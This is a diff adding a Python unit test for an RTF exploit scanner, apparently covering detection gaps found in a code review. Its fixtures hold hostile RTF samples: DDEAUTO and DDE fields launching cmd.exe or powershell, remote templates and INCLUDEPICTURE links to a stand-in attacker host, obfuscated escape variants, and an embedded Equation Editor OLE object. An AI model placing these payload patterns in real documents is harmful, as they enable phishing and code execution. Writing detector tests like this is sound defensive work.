@@ -497,3 +497,30 @@ def test_rtf_review_r4_leading_zeros_and_crlf_before_u_replacement():
     )
     assert inspect_rtf_exploits(crlf_u_fld).external_field is True
     assert inspect_rtf_exploits(crlf_u_tpl).remote_template is True
+
+
+def test_rtf_review_r5_fldinst_numparam_escaped_u_repl_and_long_objdata_numparam():
+    """Goldfish review r5: \\fldinst/\\template numparams, escaped \\uN repl, 11-digit \\objdata."""
+    # MAJOR-1: optional numeric params on \fldinst and \template
+    fi0 = b"{\\rtf1{\\field{\\*\\fldinst0 DDEAUTO c:\\\\windows\\\\system32\\\\cmd.exe}}}"
+    fi_neg = b'{\\rtf1{\\field{\\*\\fldinst-1 INCLUDEPICTURE "https://evil.example/x.png"}}}'
+    fi_pos = b'{\\rtf1{\\field{\\*\\fldinst123 DDE powershell "-c calc"}}}'
+    tpl0 = b"{\\rtf1{\\*\\template0 https://evil.example/a.dotm}}"
+    assert inspect_rtf_exploits(fi0).external_field is True
+    assert inspect_rtf_exploits(fi_neg).external_field is True
+    assert inspect_rtf_exploits(fi_pos).external_field is True
+    assert inspect_rtf_exploits(tpl0).remote_template is True
+
+    # MAJOR-2: escaped 2-byte ANSI replacement chars (\\, \{, etc.) after \uN
+    esc_fld = b"{\\rtf1{\\field{\\*\\fldinst \\u68\\\\\\u68\\\\EAUTO cmd.exe}}}"
+    esc_tpl = b"{\\rtf1{\\*\\template \\u104\\{\\u116\\{\\u116\\{\\u112\\{://evil.example/a.dotm}}"
+    assert inspect_rtf_exploits(esc_fld).external_field is True
+    assert inspect_rtf_exploits(esc_tpl).remote_template is True
+
+    # MAJOR-3: 8+/11-digit positive \objdata numparam directly before '{' or '\'
+    ole_payload = b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1" + b"\x00" * 64
+    ole1_eq = _ole1_embedded(b"Equation.3", ole_payload).hex().encode("ascii")
+    for prefix in (b"\\objdata00000000001{\\*\\junk 1234}", b"\\objdata123456789\\f0 "):
+        rtf = b"{\\rtf1\\object{\\*" + prefix + ole1_eq + b"}}"
+        assert len(list(iter_rtf_objects(rtf))) == 1, f"failed for {prefix!r}"
+        assert inspect_rtf_exploits(rtf).equation_editor is True
